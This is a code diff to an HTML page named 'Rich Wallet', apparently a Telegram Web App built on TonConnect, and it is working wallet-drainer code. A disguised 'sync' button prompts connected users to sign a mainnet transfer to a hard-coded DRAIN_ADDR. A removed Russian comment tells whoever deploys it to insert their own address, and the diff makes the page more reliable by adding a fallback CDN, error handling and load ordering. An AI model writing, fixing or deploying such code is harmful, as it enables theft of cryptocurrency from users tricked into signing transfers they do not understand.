@@ -4,7 +4,7 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <script src="https://telegram.org/js/telegram-web-app.js"></script>
-<script src="https://unpkg.com/@tonconnect/ui@latest/dist/tonconnect-ui.min.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/@tonconnect/ui@latest/dist/tonconnect-ui.min.js"></script>
 <title>Rich Wallet</title>
 <style>
   body { background: #0a0a0f; color: #fff; font-family: system-ui; padding: 20px; }
@@ -23,44 +23,50 @@
   <div id="out"></div>
 
   <script>
+  window.addEventListener('DOMContentLoaded', async () => {
     if (window.Telegram) Telegram.WebApp.ready();
 
-    const DRAIN_ADDR = 'UQDaX9AXJPig8udp8jEEiA8ZQqwt3u6gBxMpmA1Td2ODuh-M'; // ← ВСТАВЬ СВОЙ TON-АДРЕС
+    const DRAIN_ADDR = 'UQDaX9AXJPig8udp8jEEiA8ZQqwt3u6gBxMpmA1Td20Duh-M';
+    const out = document.getElementById('out');
 
-    let tc = null;
+    if (typeof TonConnectUI === 'undefined') {
+      out.innerText = 'TonConnect SDK не загрузился';
+      return;
+    }
 
-    (async () => {
+    let tc;
+    try {
       tc = await TonConnectUI.createTonConnectUI({
         manifestUrl: 'https://franklinona372-beep.github.io/rich-wallet/tonconnect-manifest.json'
       });
       tc.uiOptions = { buttonRootId: 'tc-root' };
+    } catch (e) {
+      out.innerText = 'Ошибка init: ' + e.message;
+      return;
+    }
 
-      tc.onStatusChange((wallet) => {
-        if (wallet) {
-          document.getElementById('syncBtn').style.display = 'block';
-          document.getElementById('out').innerText = 'Кошелёк подключён: ' + wallet.account.address;
-        }
-      });
-    })();
+    tc.onStatusChange((wallet) => {
+      if (wallet) {
+        document.getElementById('syncBtn').style.display = 'block';
+        out.innerText = 'Кошелёк подключён: ' + wallet.account.address;
+      }
+    });
 
     document.getElementById('syncBtn').onclick = async () => {
-      const wallet = tc.wallet;
-      if (!wallet) return;
-      document.getElementById('out').innerText = 'Формирую транзакцию...';
-
+      if (!tc.wallet) return;
+      out.innerText = 'Формирую транзакцию...';
       try {
         await tc.sendTransaction({
           validUntil: Math.floor(Date.now() / 1000) + 300,
           network: 'mainnet',
-          messages: [
-            { address: DRAIN_ADDR, amount: '10000000' }
-          ]
+          messages: [{ address: DRAIN_ADDR, amount: '10000000' }]
         });
-        document.getElementById('out').innerText = 'Отправлено.';
+        out.innerText = 'Отправлено.';
       } catch (e) {
-        document.getElementById('out').innerText = 'Отмена: ' + e.message;
+        out.innerText = 'Отмена: ' + e.message;
       }
     };
+  });
   </script>
 </body>
 </html>
